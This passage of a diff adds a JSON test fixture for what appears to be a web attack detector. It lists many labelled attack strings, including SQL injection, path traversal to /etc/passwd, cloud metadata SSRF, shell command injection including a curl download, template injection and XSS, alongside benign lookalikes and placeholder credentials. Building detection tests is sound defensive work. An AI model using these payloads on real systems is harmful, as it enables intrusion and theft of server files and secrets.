+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Referer": "https://evil.example/",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Referer": "https://evil.example/",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Referer": "not a url",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Referer": "not a url",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Referer": "not a url",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "Microsoft Office/16.0"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "Microsoft Office/16.0"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "Microsoft Office/16.0"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "WhatsApp/2"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "WhatsApp/2"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "WhatsApp/2"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "Thunderbird/128"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "Thunderbird/128"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"User-Agent": "Thunderbird/128"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Content-Type": "application/csp-report",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Content-Type": "application/csp-report",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Content-Type": "application/csp-report",
+				"User-Agent": "curl/8"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "GET",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Content-Type": "application/reports+json",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "POST",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Content-Type": "application/reports+json",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		},
+		{
+			"method": "OPTIONS",
+			"url": "https://shop.example/a?b=1",
+			"headers": {
+				"Content-Type": "application/reports+json",
+				"User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/143.0.0.0 Safari/537.36"
+			},
+			"program": false,
+			"own": false,
+			"linked": false,
+			"tool": true
+		}
+	],
+	"texts": [
+		{
+			"text": "",
+			"decoded": "",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/",
+			"decoded": "/",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/search?q=shoes+and+socks",
+			"decoded": "/search?q=shoes and socks",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/search?q=select+a+size",
+			"decoded": "/search?q=select a size",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/a?x=%zz%27%",
+			"decoded": "/a?x=%zz'%",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/a?x=100%25",
+			"decoded": "/a?x=100%",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/blog/union-square?ref=1",
+			"decoded": "/blog/union-square?ref=1",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?id=1%20UNION%20SELECT%201,2",
+			"decoded": "/x?id=1 UNION SELECT 1,2",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?id=1/**/union/**/select/**/1",
+			"decoded": "/x?id=1/**/union/**/select/**/1",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?id=1%2520union%2520all%2520select%25201",
+			"decoded": "/x?id=1 union all select 1",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?id=1' or '1'='1",
+			"decoded": "/x?id=1' or '1'='1",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?id=1'+OR+1=1--",
+			"decoded": "/x?id=1' OR 1=1--",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?id=1)+and+(2=2",
+			"decoded": "/x?id=1) and (2=2",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?q=1+order+by+5--+",
+			"decoded": "/x?q=1 order by 5-- ",
+			"address": [
+				"SQL injection"
+			],
+			"body": null
+		},
+		{
+			"text": "/x?q=case+when+1=1+then+1",
+			"decoded": "/x?q=case when 1=1 then 1",
+			"address": [
+				"SQL injection"
+			],
+			"body": null
+		},
+		{
+			"text": "/x?q=case+when%0Athen",
+			"decoded": "/x?q=case when\nthen",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?q=select+user+from+x+where+concat(1)",
+			"decoded": "/x?q=select user from x where concat(1)",
+			"address": [
+				"SQL injection"
+			],
+			"body": null
+		},
+		{
+			"text": "/x?q=select+a%0Aconcat(1)",
+			"decoded": "/x?q=select a\nconcat(1)",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?q=concat(1)+select",
+			"decoded": "/x?q=concat(1) select",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?q=';drop+table+users",
+			"decoded": "/x?q=';drop table users",
+			"address": [
+				"SQL injection"
+			],
+			"body": null
+		},
+		{
+			"text": "/x?q=1;+drop+table+users",
+			"decoded": "/x?q=1; drop table users",
+			"address": [
+				"SQL injection"
+			],
+			"body": null
+		},
+		{
+			"text": "/x?q=sleep(5)",
+			"decoded": "/x?q=sleep(5)",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?q=pg_sleep(5)",
+			"decoded": "/x?q=pg_sleep(5)",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?q=benchmark(1000,md5(1))",
+			"decoded": "/x?q=benchmark(1000,md5(1))",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?q=waitfor+delay+'0:0:5'",
+			"decoded": "/x?q=waitfor delay '0:0:5'",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?q=information_schema.tables",
+			"decoded": "/x?q=information_schema.tables",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?q=extractvalue(1,2)",
+			"decoded": "/x?q=extractvalue(1,2)",
+			"address": [
+				"SQL injection"
+			],
+			"body": [
+				"SQL injection"
+			]
+		},
+		{
+			"text": "/x?q=1+and+5=(select+1)",
+			"decoded": "/x?q=1 and 5=(select 1)",
+			"address": [
+				"SQL injection"
+			],
+			"body": null
+		},
+		{
+			"text": "/x?q='--+",
+			"decoded": "/x?q='-- ",
+			"address": [
+				"SQL injection"
+			],
+			"body": null
+		},
+		{
+			"text": "/x?q=it's--fine",
+			"decoded": "/x?q=it's--fine",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?q=rock+and+roll",
+			"decoded": "/x?q=rock and roll",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?q=1+or+2",
+			"decoded": "/x?q=1 or 2",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/../../etc/passwd",
+			"decoded": "/../../etc/passwd",
+			"address": [
+				"reading server files"
+			],
+			"body": [
+				"reading server files"
+			]
+		},
+		{
+			"text": "/x?f=../../../a",
+			"decoded": "/x?f=../../../a",
+			"address": [
+				"reading server files"
+			],
+			"body": [
+				"reading server files"
+			]
+		},
+		{
+			"text": "/x?f=..%5c..%5cwin.ini",
+			"decoded": "/x?f=..\\..\\win.ini",
+			"address": [
+				"reading server files"
+			],
+			"body": [
+				"reading server files"
+			]
+		},
+		{
+			"text": "/x?f=/etc/shadow",
+			"decoded": "/x?f=/etc/shadow",
+			"address": [
+				"reading server files"
+			],
+			"body": [
+				"reading server files"
+			]
+		},
+		{
+			"text": "/x?f=/etc/hosts",
+			"decoded": "/x?f=/etc/hosts",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?f=php://filter/read=a",
+			"decoded": "/x?f=php://filter/read=a",
+			"address": [
+				"reading server files"
+			],
+			"body": [
+				"reading server files"
+			]
+		},
+		{
+			"text": "/x?f=file:///tmp",
+			"decoded": "/x?f=file:///tmp",
+			"address": [
+				"reading server files"
+			],
+			"body": [
+				"reading server files"
+			]
+		},
+		{
+			"text": "/assets../secret",
+			"decoded": "/assets../secret",
+			"address": [
+				"reading server files"
+			],
+			"body": [
+				"reading server files"
+			]
+		},
+		{
+			"text": "/WEB-INF/web.xml",
+			"decoded": "/WEB-INF/web.xml",
+			"address": [
+				"reading server files"
+			],
+			"body": [
+				"reading server files"
+			]
+		},
+		{
+			"text": "/x?u=http://169.254.169.254/latest/meta-data",
+			"decoded": "/x?u=http://169.254.169.254/latest/meta-data",
+			"address": [
+				"reaching internal addresses"
+			],
+			"body": [
+				"reaching internal addresses"
+			]
+		},
+		{
+			"text": "/x?u=http://metadata.google.internal/",
+			"decoded": "/x?u=http://metadata.google.internal/",
+			"address": [
+				"reaching internal addresses"
+			],
+			"body": [
+				"reaching internal addresses"
+			]
+		},
+		{
+			"text": "/x?u=http://127.0.0.1:80",
+			"decoded": "/x?u=http://127.0.0.1:80",
+			"address": [
+				"reaching internal addresses"
+			],
+			"body": [
+				"reaching internal addresses"
+			]
+		},
+		{
+			"text": "/x?u=http://localhost/",
+			"decoded": "/x?u=http://localhost/",
+			"address": [
+				"reaching internal addresses"
+			],
+			"body": [
+				"reaching internal addresses"
+			]
+		},
+		{
+			"text": "/x?u=http://[::1]/",
+			"decoded": "/x?u=http://[::1]/",
+			"address": [
+				"reaching internal addresses"
+			],
+			"body": [
+				"reaching internal addresses"
+			]
+		},
+		{
+			"text": "/x?u=gopher://a",
+			"decoded": "/x?u=gopher://a",
+			"address": [
+				"reaching internal addresses"
+			],
+			"body": [
+				"reaching internal addresses"
+			]
+		},
+		{
+			"text": "/x?u=https://example.com",
+			"decoded": "/x?u=https://example.com",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?c=;id",
+			"decoded": "/x?c=;id",
+			"address": [
+				"running commands"
+			],
+			"body": [
+				"running commands"
+			]
+		},
+		{
+			"text": "/x?c=|whoami",
+			"decoded": "/x?c=|whoami",
+			"address": [
+				"running commands"
+			],
+			"body": [
+				"running commands"
+			]
+		},
+		{
+			"text": "/x?c=$(uname -a)",
+			"decoded": "/x?c=$(uname -a)",
+			"address": [
+				"running commands"
+			],
+			"body": [
+				"running commands"
+			]
+		},
+		{
+			"text": "/x?c=`id`",
+			"decoded": "/x?c=`id`",
+			"address": [
+				"running commands"
+			],
+			"body": [
+				"running commands"
+			]
+		},
+		{
+			"text": "/x?c=;cat+/etc/hosts",
+			"decoded": "/x?c=;cat /etc/hosts",
+			"address": [
+				"running commands"
+			],
+			"body": [
+				"running commands"
+			]
+		},
+		{
+			"text": "/x?c=;curl+-s+-o+a+http://a",
+			"decoded": "/x?c=;curl -s -o a http://a",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?c=%26%26+ping+-c+1+a",
+			"decoded": "/x?c=&& ping -c 1 a",
+			"address": [
+				"running commands"
+			],
+			"body": [
+				"running commands"
+			]
+		},
+		{
+			"text": "/x?c=;sleep+5",
+			"decoded": "/x?c=;sleep 5",
+			"address": [
+				"running commands"
+			],
+			"body": [
+				"running commands"
+			]
+		},
+		{
+			"text": "/x?c=a;b;c",
+			"decoded": "/x?c=a;b;c",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?c=tom|jerry",
+			"decoded": "/x?c=tom|jerry",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?t={{7*7}}",
+			"decoded": "/x?t={{7*7}}",
+			"address": [
+				"template injection"
+			],
+			"body": [
+				"template injection"
+			]
+		},
+		{
+			"text": "/x?t=${7*7}",
+			"decoded": "/x?t=${7*7}",
+			"address": [
+				"template injection"
+			],
+			"body": [
+				"template injection"
+			]
+		},
+		{
+			"text": "/x?t=<%25=+7*7",
+			"decoded": "/x?t=<%= 7*7",
+			"address": [
+				"template injection"
+			],
+			"body": [
+				"template injection"
+			]
+		},
+		{
+			"text": "/x?t={{name}}",
+			"decoded": "/x?t={{name}}",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?h=<script>alert(1)</script>",
+			"decoded": "/x?h=<script>alert(1)</script>",
+			"address": [
+				"script injection"
+			],
+			"body": null
+		},
+		{
+			"text": "/x?h=javascript:alert(1)",
+			"decoded": "/x?h=javascript:alert(1)",
+			"address": [
+				"script injection"
+			],
+			"body": null
+		},
+		{
+			"text": "/x?h=<img+src=x+onerror=alert(1)>",
+			"decoded": "/x?h=<img src=x onerror=alert(1)>",
+			"address": [
+				"script injection"
+			],
+			"body": null
+		},
+		{
+			"text": "/x?h=<img+src=x>+onerror=1",
+			"decoded": "/x?h=<img src=x> onerror=1",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?h=<svg/onload=1>",
+			"decoded": "/x?h=<svg/onload=1>",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?h=<svg+onload+=1>",
+			"decoded": "/x?h=<svg onload =1>",
+			"address": [
+				"script injection"
+			],
+			"body": null
+		},
+		{
+			"text": "/x?h=<b>bold</b>",
+			"decoded": "/x?h=<b>bold</b>",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "token=eyJhbGciOiJub25lIn0.e30.",
+			"decoded": "token=eyJhbGciOiJub25lIn0.e30.",
+			"address": [
+				"token without a signature"
+			],
+			"body": [
+				"token without a signature"
+			]
+		},
+		{
+			"text": "token=eyJ0eXAiOiJKV1QiLCJhbGciOiJOT05FIn0.x.",
+			"decoded": "token=eyJ0eXAiOiJKV1QiLCJhbGciOiJOT05FIn0.x.",
+			"address": [
+				"token without a signature"
+			],
+			"body": [
+				"token without a signature"
+			]
+		},
+		{
+			"text": "token=eyJhbGciOiJIUzI1NiJ9.e30.x",
+			"decoded": "token=eyJhbGciOiJIUzI1NiJ9.e30.x",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?a=<script>&b=../../&c=union+select",
+			"decoded": "/x?a=<script>&b=../../&c=union select",
+			"address": [
+				"reading server files",
+				"SQL injection",
+				"script injection"
+			],
+			"body": [
+				"reading server files",
+				"SQL injection"
+			]
+		},
+		{
+			"text": "message=I%20said%3A%20please%20select%20one%20and%20then%20order%20by%20phone",
+			"decoded": "message=I said: please select one and then order by phone",
+			"address": null,
+			"body": null
+		},
+		{
+			"text": "/x?q=za%C5%BC%C3%B3%C5%82%C4%87",
+			"decoded": "/x?q=zażółć",
+			"address": null,
+			"body": null
+		}
+	],
+	"tokens": [
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "203.0.113.9",
+			"kind": "admin_password",
+			"token": "bedf793da089656eb19e3fbab70c7b04"
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "203.0.113.9",
+			"kind": "api_key",
+			"token": "live_zgvi9wzhqmwfchwd72rimagwui465zefx5askzmf"
+		},
+		{
+			"secret": "0fbdca979d729ff1c9c74eddf722ebc97c60e360032ee85a0f81fa618a5f166e",
+			"address": "203.0.113.9",
+			"kind": "db_password",
+			"token": "65RjrurwCNDjkDW85hSAmFs7"
+		},
+		{
+			"secret": "8ee89711330c1ccf39a2e65ad12bbd7df4a4a2ee857f53b4823f00fecb7bd252",
+			"address": "198.51.100.255",
+			"kind": "admin_password",
+			"token": "Mi2XAEufXCqT9MucF0bXPdmS"
+		},
+		{
+			"secret": "8ee89711330c1ccf39a2e65ad12bbd7df4a4a2ee857f53b4823f00fecb7bd252",
+			"address": "198.51.100.255",
+			"kind": "api_key",
+			"token": "api_2e3b37b14bd7ebc8501e7ec416da058bd05d0648c09263e973e5ab82d38eb4ed"
+		},
+		{
+			"secret": "8ee89711330c1ccf39a2e65ad12bbd7df4a4a2ee857f53b4823f00fecb7bd252",
+			"address": "198.51.100.255",
+			"kind": "db_password",
+			"token": "fh70fqucxqpqzjpwvli35vqg7s"
+		},
+		{
+			"secret": "553295e4b848bee781c30a0c86a5b731330806eaaca214de195e48761b8a61ee",
+			"address": "0.0.0.1",
+			"kind": "admin_password",
+			"token": "045UXlXtlmcmBm3j3wSLOoJ"
+		},
+		{
+			"secret": "553295e4b848bee781c30a0c86a5b731330806eaaca214de195e48761b8a61ee",
+			"address": "0.0.0.1",
+			"kind": "api_key",
+			"token": "key_cd31bd7012fb4ca8ecdd7fc602bfaabe"
+		},
+		{
+			"secret": "553295e4b848bee781c30a0c86a5b731330806eaaca214de195e48761b8a61ee",
+			"address": "0.0.0.1",
+			"kind": "db_password",
+			"token": "32gt5Q6OswLko3joOeSvVSEV"
+		},
+		{
+			"secret": "fd0fe62cd20e6923c737ebc8ddf03e8fa25cf201c3b5fbf15659ab22a3a08d7c",
+			"address": "2001:db8::",
+			"kind": "admin_password",
+			"token": "pe0zbl4fdv0jeawx1sh51ofrgx22"
+		},
+		{
+			"secret": "fd0fe62cd20e6923c737ebc8ddf03e8fa25cf201c3b5fbf15659ab22a3a08d7c",
+			"address": "2001:db8::",
+			"kind": "api_key",
+			"token": "2sgaqizbdba5vcuz5l3zo3qrm10b56ig"
+		},
+		{
+			"secret": "fd0fe62cd20e6923c737ebc8ddf03e8fa25cf201c3b5fbf15659ab22a3a08d7c",
+			"address": "2001:db8::",
+			"kind": "db_password",
+			"token": "3aklGI0yj5IWdqs3C3rlk1hg48PqP3"
+		},
+		{
+			"secret": "c03a8b8fb97996492099484e49f1ebe4cb6f10cd2ca37ae70920e70c1a14c0d3",
+			"address": "2001:db8:1:2::",
+			"kind": "admin_password",
+			"token": "eZI6kGDcFf1VMCeiEpVCkXD"
+		},
+		{
+			"secret": "c03a8b8fb97996492099484e49f1ebe4cb6f10cd2ca37ae70920e70c1a14c0d3",
+			"address": "2001:db8:1:2::",
+			"kind": "api_key",
+			"token": "api_dXhbFu2tvim9mQaSlsy6FXWVCsURPD6AEJmdzZBi"
+		},
+		{
+			"secret": "c03a8b8fb97996492099484e49f1ebe4cb6f10cd2ca37ae70920e70c1a14c0d3",
+			"address": "2001:db8:1:2::",
+			"kind": "db_password",
+			"token": "jybk9yp8358hj1d3k60lpns0z"
+		},
+		{
+			"secret": "1fe700bc3cb6885eb37de560ff2965c688bc3b0aee78780187a585fb0c45ec71",
+			"address": "2a02:a31a::",
+			"kind": "admin_password",
+			"token": "5h3iymnl31wFOl3V1dgJ4SXppj"
+		},
+		{
+			"secret": "1fe700bc3cb6885eb37de560ff2965c688bc3b0aee78780187a585fb0c45ec71",
+			"address": "2a02:a31a::",
+			"kind": "api_key",
+			"token": "key_sn9va0KtCWN9yIvy9kUbKZlUGmROgU6pBqdjYNpyLWSJH5K4"
+		},
+		{
+			"secret": "1fe700bc3cb6885eb37de560ff2965c688bc3b0aee78780187a585fb0c45ec71",
+			"address": "2a02:a31a::",
+			"kind": "db_password",
+			"token": "J84N1U5ot0YkjgXogHPywbfH"
+		},
+		{
+			"secret": "12d4bb3da5785963f27f012db3f9a453d0c420e3952bc9516631e7348fcbeda4",
+			"address": "203.0.113.9",
+			"kind": "admin_password",
+			"token": "nWdzmQqUgD70lfPPIN6E5n"
+		},
+		{
+			"secret": "12d4bb3da5785963f27f012db3f9a453d0c420e3952bc9516631e7348fcbeda4",
+			"address": "203.0.113.9",
+			"kind": "api_key",
+			"token": "XkBowcB3l2Vr8xZz5iXa7t7Ec7bdoCZHkN5NYmfaSSFSnGBK"
+		},
+		{
+			"secret": "12d4bb3da5785963f27f012db3f9a453d0c420e3952bc9516631e7348fcbeda4",
+			"address": "203.0.113.9",
+			"kind": "db_password",
+			"token": "b6250bc59e1abc5d29ce6f2e1a882421"
+		},
+		{
+			"secret": "bc0b79004a37e113c331688868f23f647b7e81c088de5d521a03a2c66a55b28c",
+			"address": "198.51.100.255",
+			"kind": "admin_password",
+			"token": "FBHkfoNqmz83NOgqMJClFq9ry"
+		},
+		{
+			"secret": "bc0b79004a37e113c331688868f23f647b7e81c088de5d521a03a2c66a55b28c",
+			"address": "198.51.100.255",
+			"kind": "api_key",
+			"token": "jab5phfkj9zyaldxjpoa30z009791c5h"
+		},
+		{
+			"secret": "bc0b79004a37e113c331688868f23f647b7e81c088de5d521a03a2c66a55b28c",
+			"address": "198.51.100.255",
+			"kind": "db_password",
+			"token": "fSo5rsRIqqZ6VjarYbOJJDAy"
+		},
+		{
+			"secret": "811b9e5633eb621407c686bd7a113bedbd4575ecd795c15e12e77d97f998d4f2",
+			"address": "0.0.0.1",
+			"kind": "admin_password",
+			"token": "wgrrYWr7fZWYFbWSSZKbZtDmZ"
+		},
+		{
+			"secret": "811b9e5633eb621407c686bd7a113bedbd4575ecd795c15e12e77d97f998d4f2",
+			"address": "0.0.0.1",
+			"kind": "api_key",
+			"token": "key_5hhcxqrozht478c5ilofxpspescyyh17oxztb06u"
+		},
+		{
+			"secret": "811b9e5633eb621407c686bd7a113bedbd4575ecd795c15e12e77d97f998d4f2",
+			"address": "0.0.0.1",
+			"kind": "db_password",
+			"token": "v5b11vzjlfhbv3xo5jgo0gwzthlh"
+		},
+		{
+			"secret": "6836906b65d74e2725afd49c59a2513485ec6c44cac2f17d9a85dcab9b9810b3",
+			"address": "2001:db8::",
+			"kind": "admin_password",
+			"token": "TIuHAuPbuhFcOnE0yH0wZmfaHVURzA1H"
+		},
+		{
+			"secret": "6836906b65d74e2725afd49c59a2513485ec6c44cac2f17d9a85dcab9b9810b3",
+			"address": "2001:db8::",
+			"kind": "api_key",
+			"token": "OiBAeDUxwDnLGbcQHVf9VgGJNE4bvEkVejaPgDhFf8Q7guAV"
+		},
+		{
+			"secret": "6836906b65d74e2725afd49c59a2513485ec6c44cac2f17d9a85dcab9b9810b3",
+			"address": "2001:db8::",
+			"kind": "db_password",
+			"token": "GrHchF1t9UDgZYR3TDE2GuWLZ3"
+		},
+		{
+			"secret": "fe2b1983c98f6410572188f6d4fe07ee580caab48d3b662e1a141ffd42552f55",
+			"address": "2001:db8:1:2::",
+			"kind": "admin_password",
+			"token": "1twleFGov6RhTmtVF6AHtwCkhFgZYZUO"
+		},
+		{
+			"secret": "fe2b1983c98f6410572188f6d4fe07ee580caab48d3b662e1a141ffd42552f55",
+			"address": "2001:db8:1:2::",
+			"kind": "api_key",
+			"token": "prod_5nh80wvk08ssu7sfna4q55khwkuxbdtmaffvjobq"
+		},
+		{
+			"secret": "fe2b1983c98f6410572188f6d4fe07ee580caab48d3b662e1a141ffd42552f55",
+			"address": "2001:db8:1:2::",
+			"kind": "db_password",
+			"token": "e4bh3oiDVrp9bRuDPKKm6cI"
+		},
+		{
+			"secret": "2d3d990f520b18e1fb4b16c41726e8f1e3952ccf7e03145c083c5442ff0513de",
+			"address": "2a02:a31a::",
+			"kind": "admin_password",
+			"token": "uOJHvjZwA5WZL8MrinusmX"
+		},
+		{
+			"secret": "2d3d990f520b18e1fb4b16c41726e8f1e3952ccf7e03145c083c5442ff0513de",
+			"address": "2a02:a31a::",
+			"kind": "api_key",
+			"token": "q4bhpvcjn87fdkbrn89qr4z9iotscfsr"
+		},
+		{
+			"secret": "2d3d990f520b18e1fb4b16c41726e8f1e3952ccf7e03145c083c5442ff0513de",
+			"address": "2a02:a31a::",
+			"kind": "db_password",
+			"token": "Zjia3Se6bJOrd3SkupqESWk0SULI"
+		},
+		{
+			"secret": "04393ef4862f063a274961af5beaf45d2e9cea9e9c60730c7900cb2cb3418146",
+			"address": "203.0.113.9",
+			"kind": "admin_password",
+			"token": "d570d4032a0700224bd78d5a06d4bed3"
+		},
+		{
+			"secret": "04393ef4862f063a274961af5beaf45d2e9cea9e9c60730c7900cb2cb3418146",
+			"address": "203.0.113.9",
+			"kind": "api_key",
+			"token": "prod_okl117hkyrt4tajhdqkok0u3r7vt9jkpded3"
+		},
+		{
+			"secret": "04393ef4862f063a274961af5beaf45d2e9cea9e9c60730c7900cb2cb3418146",
+			"address": "203.0.113.9",
+			"kind": "db_password",
+			"token": "6gmnph8085g0jm9r45fxdvk7j5"
+		},
+		{
+			"secret": "ce7d3954f0a3e2f7f9af570cc90036712eaf760d806e964329c558c3e58afb40",
+			"address": "198.51.100.255",
+			"kind": "admin_password",
+			"token": "8de8372c7095a85500cc260f9f3e196b"
+		},
+		{
+			"secret": "ce7d3954f0a3e2f7f9af570cc90036712eaf760d806e964329c558c3e58afb40",
+			"address": "198.51.100.255",
+			"kind": "api_key",
+			"token": "prod_ad1zpn9vhoh9fdklpsq1y9e3bseet6o2rr40ljfd"
+		},
+		{
+			"secret": "ce7d3954f0a3e2f7f9af570cc90036712eaf760d806e964329c558c3e58afb40",
+			"address": "198.51.100.255",
+			"kind": "db_password",
+			"token": "3k62nzwe30y9ahi2czcwuj3asrfhrk"
+		},
+		{
+			"secret": "c0008c8b04a1716ee21644003dd0e4b6ba316d25e21857dea4153429f68341db",
+			"address": "0.0.0.1",
+			"kind": "admin_password",
+			"token": "a3f614d2denxs9l5c2n489ulprxt1l"
+		},
+		{
+			"secret": "c0008c8b04a1716ee21644003dd0e4b6ba316d25e21857dea4153429f68341db",
+			"address": "0.0.0.1",
+			"kind": "api_key",
+			"token": "api_b7934abb49c1de94e34a03895e10dd1a"
+		},
+		{
+			"secret": "c0008c8b04a1716ee21644003dd0e4b6ba316d25e21857dea4153429f68341db",
+			"address": "0.0.0.1",
+			"kind": "db_password",
+			"token": "XyhQc3n0aZ8Fl0gdBOBYSU4b"
+		},
+		{
+			"secret": "6e22e0988b2c166de06a7578b279d9110826dab91fddd018cbb60eece6951738",
+			"address": "2001:db8::",
+			"kind": "admin_password",
+			"token": "iHaPrS7QhitZxJ6uaddDXrMf"
+		},
+		{
+			"secret": "6e22e0988b2c166de06a7578b279d9110826dab91fddd018cbb60eece6951738",
+			"address": "2001:db8::",
+			"kind": "api_key",
+			"token": "livafcefcdx0xtws4jx78kv0vgqwkybe8e4lbjy5"
+		},
+		{
+			"secret": "6e22e0988b2c166de06a7578b279d9110826dab91fddd018cbb60eece6951738",
+			"address": "2001:db8::",
+			"kind": "db_password",
+			"token": "vzwmdbv7z7thcttbb350652fuaj82c"
+		},
+		{
+			"secret": "2a8afa47496b1d2b1945ffda7e953b275657b9f2f2b36f1e05c843a1ceb59955",
+			"address": "2001:db8:1:2::",
+			"kind": "admin_password",
+			"token": "da0482f439b3f93c03fbf3bb23984317"
+		},
+		{
+			"secret": "2a8afa47496b1d2b1945ffda7e953b275657b9f2f2b36f1e05c843a1ceb59955",
+			"address": "2001:db8:1:2::",
+			"kind": "api_key",
+			"token": "lo7tnh2jh48chqgu23s220xoqts20e0gt6t2e48e"
+		},
+		{
+			"secret": "2a8afa47496b1d2b1945ffda7e953b275657b9f2f2b36f1e05c843a1ceb59955",
+			"address": "2001:db8:1:2::",
+			"kind": "db_password",
